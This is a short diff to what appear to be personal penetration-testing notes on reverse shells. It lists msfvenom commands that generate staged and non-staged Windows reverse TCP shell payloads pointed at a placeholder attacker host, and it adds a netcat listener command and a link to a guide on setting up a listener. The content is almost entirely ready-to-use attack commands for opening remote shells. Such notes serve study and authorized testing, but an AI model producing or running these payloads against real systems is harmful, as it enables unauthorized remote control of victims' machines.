@@ -11,9 +11,11 @@
 * shell
 
 Non-staged: Payload in one go. windows/shell_reverse_tcp
+* nc -lnvp
 * `msfvenom -p windows/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
 
 Staged: Payload in two parts. windows/shell/reverse_tcp
+* Use multi-handler: [here](https://github.com/lethanhtung01011980/Notes/wiki/Create-reverse-shell-listener)
 * `msfvenom -p windows/shell/reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_staged.py`
 
 For Linux
